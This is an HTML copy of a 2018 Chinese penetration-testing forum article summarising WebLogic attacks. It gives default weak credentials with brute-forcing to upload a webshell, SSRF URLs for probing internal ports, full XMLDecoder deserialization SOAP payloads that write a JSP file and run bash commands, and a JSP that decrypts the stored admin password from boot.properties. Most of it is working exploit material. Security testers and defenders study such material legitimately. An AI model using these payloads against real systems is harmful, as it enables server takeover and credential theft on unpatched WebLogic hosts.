@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>针对weblogic测试的一些小总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>针对weblogic测试的一些小总结</h1>
+
+<div class="meta">
+
+作者：5ecurity
+
+<br>
+
+发布时间：2018-03-04 12:27:09
+
+<br>
+
+浏览：5183
+
+&nbsp;&nbsp;
+
+评论：7
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">针对weblogic测试的一些小总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-03-04 12:27:09</span>
+<span class="meta_comments"><a href="articles-44476.html#comments">7</a></span>
+                        <span class="meta_author"><a href="members-profile-12025.html" title="5ecurity" rel="author" class="article-meta-data"><i class="fa fa-user"></i>5ecurity</a></span>
+                        <span class="meta_eyes">5183</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><p align="center"><strong><font size="6">针对weblogic测试的一些小总结</font></strong></p><br>
+<br>
+<strong><font size="5">5ecurity团队（5ecurity.cn）成员 linkally（<a href="/cdn-cgi/l/email-protection#4a262324212b2626330a7f2f293f38233e33642924"><span class="__cf_email__" data-cfemail="137f7a7d78727f7f6a5326767066617a676a3d707d">[email&nbsp;protected]</span></a>）总结汇总</font></strong><br>
+<br>
+<strong><font size="5">1.管理员登录页面弱密码</font></strong><br>
+<br>
+Weblogic的端口一般为7001，弱密码一般为weblogic/Oracle@123 or weblogic，或者根据具体情况进行猜测，公司名，人名等等，再有就可以用burpsuite的intruder进行暴力破解，一旦成功就可以上传war包getshell。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18030412236553b6ca914ecfc8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18030412236553b6ca914ecfc8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="5">2.weblogic ssrf</font></strong><br>
+<br>
+Oracle WebLogic web server即可以被外部主机访问，同时也允许访问内部主机。如果存在此url&nbsp;&nbsp;<a href="https://www.t00ls.com/" target="_blank">http://192.168.8.128:7001/uddiexplorer/SearchPublicRegistries.jsp</a> 都会存在ssrf<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223ef71179cd1e7476b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223ef71179cd1e7476b.png" class="size-full visible animated" width="480px"></a></div><br>
+下面我们监听一下192.168.1.59:139的139端口（开启）跟138端口（未开启）的返回，端口的开启情况，<br>
+<a href="https://www.t00ls.com/" target="_blank">http://192.168.8.128:7001/uddiexplorer/SearchPublicRegistries.jsp?operator=http://192.168.1.59:139&amp;a ... Searchfor=&amp;selfor=Business+location&amp;btnSubmit=Search</a><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223555b6138c2c6078d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223555b6138c2c6078d.png" class="size-full visible animated" width="480px"></a></div><br>
+<a href="https://www.t00ls.com/" target="_blank">http://192.168.8.128:7001/uddiexplorer/SearchPublicRegistries.jsp?operator=http://192.168.1.59:138&amp;a ... Searchfor=&amp;selfor=Business+location&amp;btnSubmit=Search</a><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223806b04f4f1533bb8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223806b04f4f1533bb8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="5">3 .weblogic反序列化</font></strong><br>
+Wenlogic反序列化的漏洞已经被爆出很长时间，网上可以找出各种各样的工具，在这里我就不在多提了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18030412230f277bba59e119ba.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18030412230f277bba59e119ba.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223967de9ae9069ab45.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223967de9ae9069ab45.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="5">4.weblogic_uac</font></strong><br>
+第一步&nbsp;&nbsp;抓取<a href="https://www.t00ls.com/" target="_blank">http://x.x.x.x:7001/wls-wsat/CoordinatorPortType</a>&nbsp;&nbsp;对其发起POST请求(任意包都可以，只要url对就可以)<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223bd066f67d4a64b43.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223bd066f67d4a64b43.png" class="size-full visible animated" width="480px"></a></div><br>
+第二步&nbsp;&nbsp;加入Content-Type:text/xml<br>
+第三步&nbsp;&nbsp;在body中放入payload<br>
+&lt;soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"&gt;<br>
+&nbsp;&nbsp;&lt;soapenv:Header&gt;<br>
+&nbsp; &nbsp; &lt;work:WorkContext xmlns:work="http://bea.com/2004/06/soap/workarea/"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;java&gt;&lt;java version="1.4.0" class="java.beans.XMLDecoder"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;object class="java.io.PrintWriter"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;string&gt;servers/AdminServer/tmp/_WL_internal/bea_wls_internal/9j4dqk/war/a.jsp&lt;/string&gt;&lt;void method="println"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;string&gt;&lt;![CDATA[此处放马（因为马的代码量太长顾不在此处展示ps:此处上传的不要带有中文要不会报错，可删掉中文上传，也可进行编码处理）<br>
+]]&gt;&lt;/string&gt;&lt;/void&gt;&lt;void method="close"/&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/object&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/java&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;/java&gt;<br>
+&nbsp; &nbsp; &lt;/work:WorkContext&gt;<br>
+&nbsp;&nbsp;&lt;/soapenv:Header&gt;<br>
+&lt;soapenv:Body/&gt;<br>
+&lt;/soapenv:Envelope&gt;<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223278c5eeb06d01c07.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223278c5eeb06d01c07.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/180304122343dcd2094d8e3f92.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/180304122343dcd2094d8e3f92.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+以上为默认路径，如果不是默认路径同时又是linux系统可用以下payload爆出路径<br>
+&lt;soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"&gt;<br>
+&nbsp; &nbsp;&lt;soapenv:Header&gt;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;&lt;work:WorkContext xmlns:work="http://bea.com/2004/06/soap/workarea/"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;java version="1.8.0_131" class="java.beans.xmlDecoder"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;void class="java.lang.ProcessBuilder"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;array class="java.lang.String" length="3"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;void index="0"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;string&gt;/bin/bash&lt;/string&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/void&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;void index="1"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;string&gt;-c&lt;/string&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/void&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;void index="2"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;string&gt;find $DOMAIN_HOME -type d -name bea_wls_internal|while read f;do find $f -type d -name war;done|while read ff;do echo $ff &gt;$ff/a.txt;done&lt;/string&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/void&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;/array&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;void method="start"/&gt;&lt;/void&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/java&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp; &lt;/work:WorkContext&gt;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;&lt;/soapenv:Header&gt;<br>
+&nbsp; &nbsp;&lt;soapenv:Body/&gt;<br>
+ &lt;/soapenv:Envelope&gt;<br>
+<br>
+<strong><font size="5">5.weblogic 在线与离线解密</font></strong><br>
+如有webshell可进行在线解密<br>
+把一下代码放入服务器进行访问，红色字体weblogic的加密密码，可在boot.properties文件中找到。路径为../../../Server/security/boot.properties<div id="code0"><pre><code>&lt;%@page pageEncoding="utf-8"%&gt;<br>
+&lt;%@page import="weblogic.security.internal.*,weblogic.security.internal.encryption.*"%&gt;<br>
+&lt;%<br>
+&nbsp; &nbsp;EncryptionService es = null;<br>
+&nbsp; &nbsp;ClearOrEncryptedService ces = null;<br>
+&nbsp; &nbsp; String s = null;<br>
+&nbsp; &nbsp; s="{AES}wfFNcH6k+9Nz22r1gCMnylgUr9Ho5kz8nDgib/TuOZU=";<br>
+&nbsp; &nbsp; es = SerializedSystemIni.getEncryptionService();<br>
+&nbsp; &nbsp; if (es == null) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp; out.println("Unable to initialize encryption service");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; ces = new ClearOrEncryptedService(es);<br>
+&nbsp; &nbsp; if (s != null) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;out.println("\nDecrypted Password is:" + ces.decrypt(s));<br>
+&nbsp; &nbsp; }<br>
+%&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18030412233acaf27c200468bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18030412233acaf27c200468bb.png" class="size-full visible animated" width="480px"></a></div><br>
+离线解密需要两个文件SerializedSystemIni.dat跟boot.properties<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803041223c16c2eaccb7fc5c8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803041223c16c2eaccb7fc5c8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="5">欢迎各位大佬来公众号“5ecutity”拍砖<br>
+<a href="https://www.t00ls.com/" target="_blank">http://5ecurity.cn</a></font></strong></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/25_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12025.html"><span>5ecurity</span></a><span class="posts">18篇文章</span><span class="posts">59篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
